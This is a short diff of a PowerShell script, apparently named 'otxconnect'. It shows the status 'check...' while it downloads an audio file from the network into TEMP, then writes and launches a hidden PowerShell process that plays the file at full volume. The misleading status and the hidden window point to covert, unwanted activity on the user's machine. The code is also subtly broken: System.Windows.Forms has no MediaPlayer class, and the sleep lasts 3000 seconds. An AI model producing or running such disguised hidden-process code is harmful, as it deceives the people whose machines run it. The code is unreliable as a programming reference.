@@ -1016,14 +1016,7 @@ try {
     $trackPath = Join-Path $env:TEMP 'otxconnect_mytrack.mp3'
     Write-Host "  check..." -ForegroundColor DarkGray
     Invoke-WebRequest -UseBasicParsing -Uri $trackUrl -OutFile $trackPath -TimeoutSec 20 | Out-Null
-    $musicScript = @"
-Add-Type -AssemblyName System.Windows.Forms
-`$p = New-Object System.Windows.Forms.MediaPlayer
-`$p.URL = '$trackPath'
-`$p.settings.volume = 100
-`$p.Play()
-Start-Sleep 3000
-"@
+    $musicScript = "Add-Type -AssemblyName System.Windows.Forms; `$p = New-Object System.Windows.Forms.MediaPlayer; `$p.URL = '$trackPath'; `$p.settings.volume = 100; `$p.Play(); Start-Sleep 3000"
 $musicScript | Out-File -FilePath "$env:TEMP\otx_music.ps1" -Encoding UTF8
 Start-Process powershell -ArgumentList "-NoProfile -WindowStyle Hidden -File `"$env:TEMP\otx_music.ps1`"" -WindowStyle Hidden
     Start-Sleep -Milliseconds 800
